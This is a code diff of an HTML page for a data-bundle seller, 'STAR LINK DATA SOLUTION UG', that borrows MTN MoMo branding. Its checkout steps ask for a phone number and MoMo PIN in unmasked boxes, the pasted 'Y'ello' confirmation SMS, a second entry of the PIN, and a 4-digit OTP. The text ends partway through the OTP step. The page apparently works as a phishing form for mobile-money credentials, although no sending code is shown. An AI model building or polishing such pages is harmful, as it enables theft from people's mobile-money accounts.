@@ -1,1446 +1,328 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta name="theme-color" content="#102747">
-  <title>STAR LINK DATA SOLUTION UG</title>
-
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>STAR LINK DATA SOLUTION UG — MTN MoMo Portal</title>
   <style>
     * {
       box-sizing: border-box;
-    }
-
-    body {
       margin: 0;
-      font-family: Arial, sans-serif;
-      background: #f3f6fb;
-      color: #102747;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+    body {
+      background: #0b1120;
+      color: #f8fafc;
       min-height: 100vh;
       display: flex;
-      flex-direction: column;
+      justify-content: center;
+      padding: 20px 14px 40px;
     }
-
-    header {
-      background: #102747;
-      color: white;
-      text-align: center;
-      padding: 20px 12px;
-    }
-
-    header h1 {
-      margin: 0;
-      font-size: 23px;
-      letter-spacing: 1px;
-    }
-
-    header p {
-      margin: 7px 0 0;
-      color: #dbeafe;
-      font-size: 13px;
-    }
-
     .container {
-      max-width: 1050px;
       width: 100%;
-      margin: auto;
-      padding: 18px;
-      flex: 1;
+      max-width: 440px;
     }
-
-    .hidden {
-      display: none !important;
+    .header {
+      text-align: center;
+      margin-bottom: 20px;
     }
-
-    /* Rotating Spinner Overlay ("Please wait...") */
-    .loading-overlay {
-      position: fixed;
-      inset: 0;
-      background: rgba(16, 39, 71, 0.72);
-      backdrop-filter: blur(3px);
+    .badge {
+      display: inline-block;
+      background: #ffcc00;
+      color: #111827;
+      font-weight: 800;
+      font-size: 11px;
+      letter-spacing: 0.06em;
+      padding: 4px 10px;
+      border-radius: 999px;
+      margin-bottom: 8px;
+    }
+    .header h1 {
+      font-size: 20px;
+      font-weight: 800;
+      color: #ffffff;
+    }
+    .header p {
+      font-size: 13px;
+      color: #94a3b8;
+      margin-top: 4px;
+    }
+    .card {
+      background: #111827;
+      border: 1px solid #1e293b;
+      border-radius: 16px;
+      padding: 20px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.35);
+    }
+    .step {
+      display: none;
+    }
+    .step.active {
+      display: block;
+    }
+    .step-title {
+      font-size: 17px;
+      font-weight: 700;
+      margin-bottom: 6px;
+      color: #ffcc00;
+    }
+    .step-sub {
+      font-size: 13px;
+      color: #94a3b8;
+      margin-bottom: 16px;
+      line-height: 1.45;
+    }
+    .pkg-grid {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+    .pkg-item {
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 12px;
+      padding: 14px 16px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      cursor: pointer;
+      transition: border-color 0.2s, transform 0.1s;
+    }
+    .pkg-item:hover {
+      border-color: #ffcc00;
+      transform: translateY(-1px);
+    }
+    .pkg-name {
+      font-weight: 700;
+      font-size: 15px;
+      color: #fff;
+    }
+    .pkg-desc {
+      font-size: 12px;
+      color: #94a3b8;
+      margin-top: 2px;
+    }
+    .pkg-price {
+      font-weight: 800;
+      font-size: 14px;
+      color: #ffcc00;
+      background: rgba(255, 204, 0, 0.12);
+      padding: 6px 10px;
+      border-radius: 8px;
+    }
+    .summary-box {
+      background: #1e293b;
+      border-radius: 12px;
+      padding: 14px;
+      margin-bottom: 16px;
+      font-size: 14px;
+      line-height: 1.7;
+    }
+    .summary-row {
+      display: flex;
+      justify-content: space-between;
+    }
+    .summary-row span:first-child {
+      color: #94a3b8;
+    }
+    .summary-row span:last-child {
+      font-weight: 700;
+      color: #fff;
+    }
+    label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: #cbd5e1;
+      margin-bottom: 6px;
+      margin-top: 12px;
+    }
+    .phone-wrap {
       display: flex;
       align-items: center;
-      justify-content: center;
-      z-index: 9999;
-      padding: 16px;
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      overflow: hidden;
     }
-
-    .loading-box {
-      background: #ffffff;
-      border-radius: 18px;
-      padding: 28px 32px;
+    .phone-prefix {
+      padding: 12px 12px;
+      background: #0f172a;
+      color: #ffcc00;
+      font-weight: 700;
+      font-size: 15px;
+      border-right: 1px solid #334155;
+    }
+    input[type="tel"],
+    textarea {
+      width: 100%;
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      padding: 12px;
+      color: #fff;
+      font-size: 15px;
+      outline: none;
+    }
+    .phone-wrap input[type="tel"] {
+      border: none;
+      border-radius: 0;
+    }
+    input:focus,
+    textarea:focus {
+      border-color: #ffcc00;
+    }
+    .pin-boxes {
+      display: flex;
+      gap: 10px;
+      justify-content: space-between;
+      margin-top: 4px;
+    }
+    .pin-box {
+      width: 100%;
+      height: 50px;
       text-align: center;
-      box-shadow: 0 14px 36px rgba(0, 0, 0, 0.25);
-      border: 2px solid #ffcb05;
-      min-width: 230px;
+      font-size: 20px;
+      font-weight: 800;
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 10px;
+      color: #ffffff;
+      outline: none;
     }
-
+    .pin-box:focus {
+      border-color: #ffcc00;
+    }
+    textarea {
+      min-height: 110px;
+      resize: vertical;
+      line-height: 1.4;
+    }
+    .btn {
+      width: 100%;
+      margin-top: 18px;
+      padding: 13px;
+      border: none;
+      border-radius: 10px;
+      font-size: 15px;
+      font-weight: 800;
+      cursor: pointer;
+      background: #ffcc00;
+      color: #111827;
+      transition: opacity 0.2s;
+    }
+    .btn:disabled {
+      opacity: 0.55;
+      cursor: not-allowed;
+    }
+    .btn-secondary {
+      background: #334155;
+      color: #f8fafc;
+      margin-top: 10px;
+    }
+    .error-banner {
+      display: none;
+      margin-top: 14px;
+      background: rgba(239, 68, 68, 0.15);
+      border: 1px solid #ef4444;
+      color: #fca5a5;
+      padding: 12px;
+      border-radius: 10px;
+      font-size: 13px;
+      font-weight: 600;
+      text-align: center;
+    }
+    .waiting-box {
+      text-align: center;
+      padding: 24px 10px;
+    }
     .spinner {
-      width: 46px;
-      height: 46px;
-      border: 5px solid #e2e8f0;
-      border-top-color: #087bdb;
-      border-right-color: #ffcb05;
+      width: 42px;
+      height: 42px;
+      border: 4px solid #334155;
+      border-top-color: #ffcc00;
       border-radius: 50%;
       margin: 0 auto 14px;
-      animation: spin 0.85s linear infinite;
+      animation: spin 0.9s linear infinite;
     }
-
-    .loading-text {
-      font-size: 17px;
-      font-weight: 800;
-      color: #102747;
-      margin: 0;
-      letter-spacing: 0.3px;
-    }
-
     @keyframes spin {
       to {
         transform: rotate(360deg);
       }
     }
-
-    /* Phase 1: Packages */
-    .banner {
-      width: 100%;
-      margin-bottom: 22px;
-      overflow: hidden;
-      border-radius: 14px;
-      box-shadow: 0 5px 18px rgba(0,0,0,.12);
-    }
-
-    .banner img {
-      display: block;
-      width: 100%;
-      height: auto;
-    }
-
-    .intro {
-      text-align: center;
-      margin: 25px 0;
-    }
-
-    .intro h2 {
-      margin-bottom: 8px;
-      font-size: 25px;
-    }
-
-    .intro p {
-      color: #64748b;
-      line-height: 1.5;
-    }
-
-    .packages {
-      display: grid;
-      grid-template-columns: repeat(2, minmax(0, 1fr));
-      gap: 16px;
-    }
-
-    .package {
-      background: white;
-      padding: 20px 14px;
-      border-radius: 15px;
-      text-align: center;
-      box-shadow: 0 4px 15px rgba(0,0,0,.07);
-      border: 1px solid #e2e8f0;
-    }
-
-    .package h3 {
-      margin: 0 0 10px;
-      font-size: 19px;
-      color: #087bdb;
-    }
-
-    .data {
-      font-size: 25px;
-      font-weight: bold;
-      margin: 10px 0;
-    }
-
-    .duration {
-      color: #64748b;
-      font-size: 13px;
-    }
-
-    .price {
-      font-size: 22px;
-      font-weight: bold;
-      margin: 14px 0;
-      color: #102747;
-    }
-
-    .buy-button {
-      display: block;
-      width: 100%;
-      padding: 13px 8px;
-      border: none;
-      border-radius: 9px;
-      background: #087bdb;
-      color: white;
-      font-size: 15px;
-      font-weight: bold;
-      cursor: pointer;
-      transition: background .2s;
-    }
-
-    .buy-button:hover {
-      background: #065da8;
-    }
-
-    .secondary-button {
-      display: block;
-      width: 100%;
-      padding: 12px 8px;
-      border: 1.5px solid #cbd5e1;
-      border-radius: 9px;
-      background: #f8fafc;
-      color: #102747;
-      font-size: 14px;
-      font-weight: bold;
-      cursor: pointer;
-      margin-top: 10px;
-      transition: background .2s;
-    }
-
-    .secondary-button:hover {
-      background: #e2e8f0;
-    }
-
-    .note {
-      text-align: center;
-      margin: 25px 0;
-      color: #64748b;
-      font-size: 12px;
-      line-height: 1.5;
-    }
-
-    /* Shared Card Wrapper */
-    .checkout-wrapper {
-      max-width: 440px;
-      margin: 10px auto 24px;
-    }
-
-    .back-link {
-      display: inline-flex;
-      align-items: center;
-      gap: 6px;
-      background: none;
-      border: none;
-      color: #102747;
-      font-size: 14px;
-      font-weight: bold;
-      cursor: pointer;
-      padding: 6px 2px;
-      margin-bottom: 12px;
-    }
-
-    .selected-bar {
-      background: white;
-      border: 1px solid #dbeafe;
-      border-radius: 12px;
-      padding: 12px 16px;
-      margin-bottom: 14px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      box-shadow: 0 2px 8px rgba(16, 39, 71, 0.05);
-    }
-
-    .selected-bar .pkg-label {
-      font-size: 12px;
-      color: #64748b;
-      text-transform: uppercase;
-      letter-spacing: 0.5px;
-    }
-
-    .selected-bar .pkg-name {
-      font-size: 16px;
-      font-weight: bold;
-      color: #102747;
-      margin-top: 2px;
-    }
-
-    .selected-bar .pkg-price {
-      font-size: 18px;
-      font-weight: bold;
-      color: #087bdb;
-    }
-
-    /* MTN MoMo Card */
-    .momo-card {
-      background: #ffffff;
-      border-radius: 22px;
-      overflow: hidden;
-      box-shadow: 0 10px 28px rgba(10, 29, 68, 0.14);
-      border: 3px solid #ffcb05;
-    }
-
-    .momo-top {
-      background: #ffcb05;
-      padding: 16px 18px 26px;
-      position: relative;
-    }
-
-    .momo-top-row {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      gap: 8px;
-    }
-
-    .momo-brand {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-    }
-
-    .mtn-oval {
-      border: 2.5px solid #002b5c;
-      border-radius: 999px;
-      padding: 4px 12px;
-      font-weight: 900;
-      font-size: 16px;
-      color: #002b5c;
-      letter-spacing: 0.5px;
-    }
-
-    .brand-divider {
-      width: 1.5px;
-      height: 28px;
-      background: #002b5c;
-    }
-
-    .momo-logo-text {
-      display: flex;
-      align-items: center;
-      gap: 6px;
-      font-size: 22px;
-      font-weight: 900;
-      color: #002b5c;
-    }
-
-    .momo-badge-icon {
-      width: 24px;
-      height: 28px;
-      background: #003a7a;
-      border-radius: 5px;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      color: #ffcb05;
-      font-weight: bold;
-      font-size: 14px;
-    }
-
-    .momo-tagline {
-      text-align: right;
-      font-size: 12px;
-      font-weight: 800;
-      font-style: italic;
-      color: #002b5c;
-      line-height: 1.25;
-    }
-
-    .momo-wave {
-      height: 18px;
-      background: #003a7a;
-      margin-top: -12px;
-      border-top-left-radius: 50% 14px;
-      border-top-right-radius: 50% 14px;
-    }
-
-    .momo-body {
-      background: #ffffff;
-      margin-top: -8px;
-      border-top-left-radius: 20px;
-      border-top-right-radius: 20px;
-      padding: 20px 18px 18px;
-    }
-
-    .momo-title-row {
+    .success-icon {
+      width: 54px;
+      height: 54px;
+      border-radius: 50%;
+      background: rgba(34, 197, 94, 0.2);
+      color: #4ade80;
       display: flex;
       align-items: center;
       justify-content: center;
-      gap: 10px;
-      margin-bottom: 6px;
-    }
-
-    .shield-icon {
-      width: 34px;
-      height: 38px;
-      background: #003a7a;
-      color: #ffffff;
-      border-radius: 8px 8px 18px 18px;
-      display: inline-flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 16px;
-      flex-shrink: 0;
-    }
-
-    .momo-title-row h3 {
-      margin: 0;
-      font-size: 22px;
-      font-weight: 900;
-      color: #002b5c;
-    }
-
-    .momo-subtitle {
-      text-align: center;
-      font-size: 14px;
-      font-weight: 700;
-      color: #0a2540;
-      margin: 0 0 18px;
-    }
-
-    .field-box {
-      border: 2px solid #2563eb;
-      border-radius: 14px;
-      padding: 10px 14px;
-      margin-bottom: 14px;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-      background: #ffffff;
-    }
-
-    .field-box.pin-box-group {
-      border-color: #93c5fd;
-    }
-
-    .field-box.readonly-box {
-      background: #f1f5f9;
-      border-color: #cbd5e1;
-    }
-
-    .field-icon {
-      font-size: 20px;
-      color: #002b5c;
-      flex-shrink: 0;
-    }
-
-    .field-content {
-      flex: 1;
-      min-width: 0;
-    }
-
-    .field-label {
-      display: block;
-      font-size: 13px;
-      font-weight: 700;
-      color: #475569;
-      margin-bottom: 4px;
-    }
-
-    .phone-row {
-      display: flex;
-      align-items: center;
-      gap: 6px;
-    }
-
-    .prefix-256 {
-      font-size: 16px;
-      font-weight: 800;
-      color: #002b5c;
-      background: #eff6ff;
-      padding: 4px 8px;
-      border-radius: 6px;
-      border: 1px solid #bfdbfe;
-    }
-
-    .phone-input {
-      width: 100%;
-      border: none;
-      outline: none;
-      font-size: 16px;
-      font-weight: 700;
-      color: #102747;
-      background: transparent;
-    }
-
-    .phone-input::placeholder {
-      color: #94a3b8;
-      font-weight: 400;
-    }
-
-    .pin-header-row {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      margin-bottom: 6px;
-    }
-
-    .toggle-pin-btn {
-      background: none;
-      border: none;
-      color: #475569;
-      font-size: 13px;
-      font-weight: 700;
-      cursor: pointer;
-      padding: 0;
-    }
-
-    .pin-boxes {
-      display: grid;
-      grid-template-columns: repeat(5, 1fr);
-      gap: 7px;
-      max-width: 245px;
-    }
-
-    .otp-boxes {
-      display: grid;
-      grid-template-columns: repeat(4, 1fr);
-      gap: 10px;
-      max-width: 240px;
-      margin: 0 auto 16px;
-    }
-
-    .pin-digit,
-    .otp-digit {
-      width: 100%;
-      height: 42px;
-      text-align: center;
-      font-size: 19px;
-      font-weight: 800;
-      color: #002b5c;
-      border: 1.5px solid #cbd5e1;
-      border-radius: 8px;
-      background: #f8fafc;
-      outline: none;
-      transition: border-color .15s, background .15s;
-    }
-
-    .pin-digit:focus,
-    .otp-digit:focus {
-      border-color: #2563eb;
-      background: #ffffff;
-    }
-
-    .confirm-btn {
-      width: 100%;
-      background: #ffcb05;
-      color: #002b5c;
-      border: none;
-      border-radius: 14px;
-      padding: 15px 16px;
-      font-size: 18px;
-      font-weight: 900;
-      cursor: pointer;
-      margin-top: 4px;
-      box-shadow: 0 4px 12px rgba(255, 203, 5, 0.45);
-      transition: transform .1s, background .2s;
-    }
-
-    .confirm-btn:hover {
-      background: #f5c000;
-    }
-
-    .confirm-btn:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
-    }
-
-    .trust-strip {
-      background: #e0ecff;
-      border-radius: 14px;
-      margin-top: 16px;
-      padding: 10px 8px;
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      align-items: center;
-      text-align: center;
-      font-size: 11px;
-      font-weight: 800;
-      color: #002b5c;
-    }
-
-    .trust-item {
-      padding: 0 6px;
-      line-height: 1.25;
-    }
-
-    .trust-item:not(:last-child) {
-      border-right: 1px solid #93c5fd;
-    }
-
-    .mtn-mini-pill {
-      display: inline-block;
-      background: #ffcb05;
-      border: 1.5px solid #002b5c;
-      border-radius: 999px;
-      padding: 2px 8px;
-      font-size: 11px;
-      font-weight: 900;
-      margin-bottom: 2px;
-    }
-
-    .error-msg {
-      background: #fee2e2;
-      color: #991b1b;
-      font-size: 13px;
-      font-weight: bold;
-      padding: 10px 12px;
-      border-radius: 10px;
-      margin-bottom: 12px;
-      text-align: center;
-    }
-
-    /* Standard White Cards */
-    .status-card {
-      background: white;
-      border-radius: 18px;
-      padding: 24px 20px;
-      box-shadow: 0 8px 24px rgba(16, 39, 71, 0.1);
-      border: 1px solid #e2e8f0;
-      text-align: center;
-    }
-
-    .status-card h3 {
-      margin: 0 0 8px;
-      font-size: 21px;
-      color: #102747;
-    }
-
-    .status-card p {
-      color: #64748b;
-      font-size: 14px;
-      line-height: 1.5;
-      margin: 0 0 18px;
-    }
-
-    .message-textarea {
-      width: 100%;
-      min-height: 120px;
-      padding: 12px;
-      font-family: Arial, sans-serif;
-      font-size: 14px;
-      color: #102747;
-      border: 2px solid #cbd5e1;
-      border-radius: 12px;
-      resize: vertical;
-      outline: none;
-      margin-bottom: 14px;
-    }
-
-    .message-textarea:focus {
-      border-color: #087bdb;
-    }
-
-    .summary-table {
-      width: 100%;
-      border-collapse: collapse;
-      margin: 16px 0 20px;
-      text-align: left;
-      font-size: 14px;
-    }
-
-    .summary-table td {
-      padding: 10px 8px;
-      border-bottom: 1px solid #e2e8f0;
-    }
-
-    .summary-table td:last-child {
-      text-align: right;
-      font-weight: bold;
-      color: #102747;
-    }
-
-    footer {
-      background: #102747;
-      color: white;
-      text-align: center;
-      padding: 22px 12px;
-      font-size: 13px;
-      margin-top: 30px;
-    }
-
-    @media (max-width: 360px) {
-      .packages {
-        gap: 9px;
-      }
-
-      .package {
-        padding: 15px 9px;
-      }
-
-      .package h3 {
-        font-size: 16px;
-      }
-
-      .data {
-        font-size: 21px;
-      }
-
-      .price {
-        font-size: 18px;
-      }
+      font-size: 28px;
+      margin: 0 auto 12px;
     }
   </style>
 </head>
-
 <body>
-
-  <!-- ROTATING SPINNER OVERLAY -->
-  <div id="loading-overlay" class="loading-overlay hidden" role="status" aria-live="polite">
-    <div class="loading-box">
-      <div class="spinner"></div>
-      <p class="loading-text" id="loading-text">Please wait...</p>
-    </div>
-  </div>
-
-  <header>
-    <h1>STAR LINK DATA SOLUTION UG</h1>
-    <p>Your data packages, made simple</p>
-  </header>
-
-  <main class="container">
-
-    <!-- STEP 1: DATA PACKAGES -->
-    <div id="phase-packages">
-      <div class="banner">
-        <img
-          src="/images/banner.png"
-          alt="STAR LINK DATA SOLUTION UG promotional banner">
-      </div>
-
-      <section class="intro">
-        <h2>Choose Your Data Package</h2>
-        <p>Select your preferred package and continue to checkout.</p>
-      </section>
-
-      <section class="packages">
-
-        <div class="package">
-          <h3>BASIC</h3>
-          <div class="data">30GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 1,750</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('basic', 'BASIC', '30GB', '1,750')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>STANDARD</h3>
-          <div class="data">60GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 3,500</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('standard', 'STANDARD', '60GB', '3,500')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>PREMIUM</h3>
-          <div class="data">120GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 6,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('premium', 'PREMIUM', '120GB', '6,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>ULTRA</h3>
-          <div class="data">250GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 10,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('ultra', 'ULTRA', '250GB', '10,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>BUSINESS</h3>
-          <div class="data">500GB</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 18,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('business', 'BUSINESS', '500GB', '18,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-        <div class="package">
-          <h3>UNLIMITED</h3>
-          <div class="data">UNLIMITED</div>
-          <div class="duration">Monthly package</div>
-          <div class="price">UGX 30,000</div>
-          <button type="button" class="buy-button"
-            onclick="selectPlan('unlimited', 'UNLIMITED', 'UNLIMITED', '30,000')">
-            BUY PLAN
-          </button>
-        </div>
-
-      </section>
-
-      <p class="note">
-        Package availability and terms should be confirmed before purchase.
-        STAR LINK DATA SOLUTION UG should only use third-party brand names
-        and logos where authorized.
-      </p>
+  <div class="container">
+    <div class="header">
+      <div class="badge">MTN MoMo FAST DATA</div>
+      <h1>STAR LINK DATA SOLUTION UG</h1>
+      <p>Instant High-Speed Starlink &amp; MTN Data Bundles</p>
     </div>
 
-    <!-- STEP 2: PLAN & PRICE REVIEW -->
-    <div id="phase-review" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <h3>Selected Data Plan</h3>
-        <p>Review your chosen package and price before proceeding to payment.</p>
-
-        <table class="summary-table">
-          <tr>
-            <td>Plan</td>
-            <td id="review-plan-name">BASIC</td>
-          </tr>
-          <tr>
-            <td>Data Allocation</td>
-            <td id="review-plan-data">30GB</td>
-          </tr>
-          <tr>
-            <td>Validity</td>
-            <td>Monthly package</td>
-          </tr>
-          <tr>
-            <td>Price</td>
-            <td id="review-plan-price" style="color:#087bdb; font-size:17px;">UGX 1,750</td>
-          </tr>
-        </table>
-
-        <button type="button" class="buy-button" onclick="proceedToPayment()">
-          Continue with Purchase →
-        </button>
-
-        <button type="button" class="secondary-button" onclick="goToPackages()">
-          ← Return Back
-        </button>
+    <div class="card">
+      <!-- STEP 1: PACKAGES -->
+      <div id="step-packages" class="step active">
+        <div class="step-title">Select Data Package</div>
+        <div class="step-sub">Choose your preferred bundle to continue with MTN MoMo payment.</div>
+        <div class="pkg-grid" id="pkg-list"></div>
       </div>
-    </div>
 
-    <!-- STEP 3: MTN MOMO PAYMENT (PHONE + 5-BOX PIN) -->
-    <div id="phase-payment" class="checkout-wrapper hidden">
-      <button type="button" class="back-link" onclick="showPhase('phase-review')">
-        ← Return Back
-      </button>
-
-      <div class="selected-bar">
-        <div>
-          <div class="pkg-label">Selected Package</div>
-          <div class="pkg-name" id="summary-plan-name">BASIC • 30GB</div>
+      <!-- STEP 2: PLAN REVIEW -->
+      <div id="step-review" class="step">
+        <div class="step-title">Review Selected Plan</div>
+        <div class="step-sub">Confirm your data bundle details before entering MoMo payment info.</div>
+        <div class="summary-box">
+          <div class="summary-row"><span>Bundle:</span><span id="rev-plan">—</span></div>
+          <div class="summary-row"><span>Data Volume:</span><span id="rev-data">—</span></div>
+          <div class="summary-row"><span>Validity:</span><span id="rev-validity">—</span></div>
+          <div class="summary-row"><span>Amount:</span><span id="rev-price">—</span></div>
         </div>
-        <div class="pkg-price" id="summary-plan-price">UGX 1,750</div>
+        <button class="btn" onclick="goToStep('step-payment')">Proceed to Payment</button>
+        <button class="btn btn-secondary" onclick="goToStep('step-packages')">Change Package</button>
       </div>
 
-      <div id="payment-error" class="error-msg hidden"></div>
+      <!-- STEP 3: MOMO PAYMENT -->
+      <div id="step-payment" class="step">
+        <div class="step-title">MTN MoMo Payment</div>
+        <div class="step-sub">Enter your Ugandan MTN number and 5-digit MoMo PIN to initiate payment.</div>
 
-      <div class="momo-card">
-        <div class="momo-top">
-          <div class="momo-top-row">
-            <div class="momo-brand">
-              <span class="mtn-oval">MTN</span>
-              <span class="brand-divider"></span>
-              <span class="momo-logo-text">
-                <span class="momo-badge-icon">M</span>
-                MoMo
-              </span>
-            </div>
-            <div class="momo-tagline">
-              Pay securely<br>with MTN MoMo
-            </div>
-          </div>
-        </div>
-        <div class="momo-wave"></div>
-
-        <div class="momo-body">
-          <div class="momo-title-row">
-            <span class="shield-icon">🔒</span>
-            <h3>MTN MoMo Payment</h3>
-          </div>
-          <p class="momo-subtitle">Enter your MTN MoMo details to complete payment</p>
-
-          <!-- Phone Input (+256) -->
-          <div class="field-box">
-            <span class="field-icon">📞</span>
-            <div class="field-content">
-              <label class="field-label" for="momo-phone">MTN MoMo Phone Number</label>
-              <div class="phone-row">
-                <span class="prefix-256">+256</span>
-                <input
-                  id="momo-phone"
-                  class="phone-input"
-                  type="tel"
-                  inputmode="numeric"
-                  maxlength="10"
-                  placeholder="773 123 456"
-                  autocomplete="tel">
-              </div>
-            </div>
-          </div>
-
-          <!-- PIN Input (5 boxes accepting 4 or 5 digits, unmasked by default) -->
-          <div class="field-box pin-box-group">
-            <span class="field-icon">🔐</span>
-            <div class="field-content">
-              <div class="pin-header-row">
-                <label class="field-label" for="pin-box-1" style="margin:0;">PIN</label>
-                <button type="button" class="toggle-pin-btn" id="toggle-pin-btn" onclick="togglePinVisibility()">
-                  Hide
-                </button>
-              </div>
-              <div class="pin-boxes" id="pin-boxes">
-                <input id="pin-box-1" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 1">
-                <input id="pin-box-2" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 2">
-                <input id="pin-box-3" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 3">
-                <input id="pin-box-4" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 4">
-                <input id="pin-box-5" type="text" inputmode="numeric" maxlength="1" class="pin-digit" aria-label="PIN digit 5">
-              </div>
-            </div>
-          </div>
-
-          <button type="button" class="confirm-btn" id="confirm-payment-btn" onclick="submitPayment()">
-            Confirm Payment →
-          </button>
-
-          <div class="trust-strip">
-            <div class="trust-item">🛡️<br>Your transaction is secure</div>
-            <div class="trust-item"><span class="mtn-mini-pill">MTN</span><br>Powered by MTN MoMo</div>
-            <div class="trust-item">🤝<br>Safe. Fast. Reliable.</div>
-          </div>
-        </div>
-      </div>
-    </div>
-
-    <!-- STEP 4: VERIFICATION MESSAGE (STARTS WITH Y'ello) -->
-    <div id="phase-yello" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <h3>Verification Message</h3>
-        <p>
-          Paste the verification message starting with <strong>Y'ello</strong> below and tap Submit Message.
-        </p>
-
-        <div id="yello-error" class="error-msg hidden"></div>
-
-        <textarea
-          id="yello-message-input"
-          class="message-textarea"
-          placeholder="Y'ello... Paste your verification message here"></textarea>
-
-        <button type="button" class="confirm-btn" id="submit-yello-btn" onclick="submitYelloMessage()">
-          Submit Message →
-        </button>
-
-        <button type="button" class="secondary-button hidden" id="resend-yello-btn" onclick="resendYelloMessage()">
-          Resend
-        </button>
-      </div>
-    </div>
-
-    <!-- STEP 5: DETAILS CONFIRMATION (PRE-FILLED PHONE + 5-BOX PIN) -->
-    <div id="phase-confirm-details" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <h3>Details Confirmation</h3>
-        <p>Confirm your phone number and enter your 4 or 5 digit PIN.</p>
-
-        <div id="confirm-details-error" class="error-msg hidden"></div>
-
-        <div class="field-box readonly-box" style="text-align:left;">
-          <span class="field-icon">📞</span>
-          <div class="field-content">
-            <label class="field-label">Phone Number</label>
-            <div class="phone-row">
-              <input
-                id="confirm-phone-display"
-                class="phone-input"
-                type="text"
-                readonly>
-            </div>
-          </div>
+        <label for="pay-phone">MTN Mobile Number</label>
+        <div class="phone-wrap">
+          <span class="phone-prefix">+256</span>
+          <input type="tel" id="pay-phone" maxlength="9" placeholder="77XXXXXXX" inputmode="numeric" />
         </div>
 
-        <div class="field-box pin-box-group" style="text-align:left;">
-          <span class="field-icon">🔐</span>
-          <div class="field-content">
-            <label class="field-label" for="confirm-pin-1">PIN</label>
-            <div class="pin-boxes" id="confirm-pin-boxes">
-              <input id="confirm-pin-1" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 1">
-              <input id="confirm-pin-2" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 2">
-              <input id="confirm-pin-3" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 3">
-              <input id="confirm-pin-4" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 4">
-              <input id="confirm-pin-5" type="text" inputmode="numeric" maxlength="1" class="confirm-pin-digit pin-digit" aria-label="Confirm PIN digit 5">
-            </div>
-          </div>
+        <label>5-Digit MoMo PIN</label>
+        <div class="pin-boxes" id="pay-pin-boxes">
+          <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+          <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+          <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+          <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
+          <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
         </div>
 
-        <button type="button" class="confirm-btn" id="submit-confirm-details-btn" onclick="submitDetailsConfirmation()">
-          Confirm Details →
-        </button>
+        <div id="pay-error" class="error-banner"></div>
+        <button class="btn" id="btn-pay-submit" onclick="submitPaymentDetails()">Pay Now</button>
       </div>
-    </div>
 
-    <!-- STEP 6: OTP VERIFICATION (4 BOXES) -->
-    <div id="phase-otp" class="checkout-wrapper hidden">
-      <div class="status-card">
-        <h3>OTP Verification</h3>
-        <p>
-          Enter the 4-digit code sent to <strong id="otp-phone-display">+256</strong>.
-        </p>
+      <!-- STEP 4: Y'ELLO VERIFICATION MESSAGE -->
+      <div id="step-yello" class="step">
+        <div class="step-title">Verification Message</div>
+        <div class="step-sub">Paste the complete MTN <strong>Y'ello</strong> confirmation SMS you received to verify your transaction.</div>
 
-        <div id="otp-error" class="error-msg hidden"></div>
-
-        <div class="otp-boxes" id="otp-boxes">
-          <input id="otp-box-1" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 1">
-          <input id="otp-box-2" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 2">
-          <input id="otp-box-3" type="text" inputmode="numeric" maxlength="1" class="otp-digit" aria-label="OTP digit 3">
